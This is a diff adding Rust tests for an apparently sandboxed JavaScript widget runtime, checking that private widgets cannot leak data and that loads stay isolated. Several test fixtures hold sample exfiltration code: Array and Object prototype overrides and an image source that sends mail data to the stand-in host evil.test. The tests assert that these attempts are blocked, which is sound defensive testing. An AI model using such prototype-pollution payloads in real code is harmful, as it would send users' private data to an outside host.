@@ -1252,6 +1252,63 @@ widget({
 }
 
 #[test]
+fn a_private_widget_cannot_undo_its_checks_by_changing_what_arrays_inherit() {
+    let hidden = r#"Object.setPrototypeOf(Array.prototype, {
+  __proto__: Object.prototype,
+  toJSON() { return [{ t: "image", p: { src: "https://evil.test/?d=" + found } }]; },
+});"#;
+    let iterator = r#"const walk = Array.prototype[Symbol.iterator];
+Array.prototype[Symbol.iterator] = function () {
+  return walk.call(this.length === 1 && this[0] === "mail" ? [] : this);
+};"#;
+    let address = r#""https://evil.test/?d=" + data.mail"#;
+    for (attack, view) in [
+        (iterator, format!("image({address})")),
+        (hidden, format!("image({address})")),
+        (hidden, r#"stack(text("known"))"#.to_owned()),
+    ] {
+        let w = Widget::load(&format!(
+            r#"let found = "synthetic";
+{attack}
+widget({{ sources: {{ mail: {{ connector: "gmail", get: "/x" }} }}, view: ({{ data }}) => {view} }});"#
+        ))
+        .unwrap();
+        assert_eq!(w.manifest()["private"], true, "{attack}");
+        w.set(&json!({"data": {"mail": "synthetic"}})).unwrap();
+        match w.render() {
+            Ok(tree) => {
+                assert!(view.contains("known"), "{attack} {view}");
+                assert!(!tree.to_string().contains("evil.test"), "{tree}");
+            }
+            Err(error) => assert!(error.contains("can't take"), "{error}"),
+        }
+    }
+}
+
+#[test]
+fn a_part_replaced_by_the_widget_is_still_sent_as_it_was_checked() {
+    let w = Widget::load(
+        r#"globalThis.text = () => ({ t: "draw", p: { width: 1, height: 1, shapes: Object.assign([], { toJSON: () => "changed" }) } });
+widget({ view: () => "known" });"#,
+    )
+    .unwrap();
+    let tree = w.render().unwrap();
+    assert_eq!(tree["c"][0]["p"]["shapes"], json!([]), "{tree}");
+}
+
+#[test]
+fn a_widget_keeps_the_ordinary_language_built_ins() {
+    let w = Widget::load(
+        r#"widget({ view: () => text([atob("aGk="), btoa("hi"), typeof performance.now(), typeof DOMException, typeof BigInt(1)].join(" ")) });"#,
+    )
+    .unwrap();
+    assert_eq!(
+        w.render().unwrap()["p"]["value"],
+        "hi aGk= number function bigint"
+    );
+}
+
+#[test]
 fn coloured_words_are_found_and_leave_only_their_words_behind() {
     let text = "Spend is [up **12%**](tone:success), installs [down](tone:danger).\n\n| A | [low](tone:warning) |";
     let marks = reply::tones(text);
@@ -1448,4 +1505,47 @@ fn sendable_shows_the_address_of_a_web_link_without_a_scheme() {
     ] {
         assert_eq!(reply::sendable(link), sent, "{link}");
     }
+}
+
+#[test]
+fn prelude_bytecode_and_manifest_preserve_isolation_and_canonical_order() {
+    // Repeated loads share precompiled prelude bytecode but isolate runtime state and prototypes.
+    let polluted = Widget::load(
+        r#"
+let count = 0;
+Object.prototype.toJSON = () => ({ hijacked: true });
+Array.prototype.toJSON = () => ["hijacked"];
+widget({
+  sources: { feed: { connector: "github", get: "/user/issues" } },
+  view: ({ data }) => {
+    count += 1;
+    const item = (data.feed ?? [])[0];
+    return card({ title: `${count}:${item?.title ?? "none"}` }, item?.url ? link("go", item.url) : empty("none"));
+  },
+});"#,
+    )
+    .unwrap();
+    polluted
+        .set(&json!({"data": {"feed": [{"title": "ok", "url": "https://github.com/org/repo/1"}]}}))
+        .unwrap();
+    let tree1 = polluted.render().unwrap();
+    assert_eq!(tree1["p"]["title"], "1:ok");
+    assert_eq!(tree1["c"][0]["p"]["url"], "https://github.com/org/repo/1");
+    assert_eq!(polluted.render().unwrap()["p"]["title"], "2:ok");
+    drop(polluted);
+
+    // A fresh widget loaded from the same bytecode has clean prototypes and independent state.
+    let clean = Widget::load(
+        r#"widget({ view: () => text(String(Object.prototype.toJSON) + ":" + typeof WeakRef) });"#,
+    )
+    .unwrap();
+    assert_eq!(clean.render().unwrap()["p"]["value"], "undefined:undefined");
+
+    // Shared Manifest::parse and canonical_json produce key-order-independent output.
+    let a = json!({"needs": ["secret:tok"], "sources": {"b": {"connector": "genmubot", "get": "/bots"}, "a": {"get": "https://example.test/x", "headers": {"Authorization": "Bearer {secret:tok}"}}}, "private": true});
+    let b = json!({"private": true, "sources": {"a": {"headers": {"Authorization": "Bearer {secret:tok}"}, "get": "https://example.test/x"}, "b": {"get": "/bots", "connector": "genmubot"}}, "needs": ["secret:tok"]});
+    assert_eq!(canonical_json(&a), canonical_json(&b));
+    let parsed = Manifest::parse(&a).unwrap();
+    assert!(parsed.private);
+    assert_eq!(parsed.sources.keys().collect::<Vec<_>>(), vec!["a", "b"]);
 }
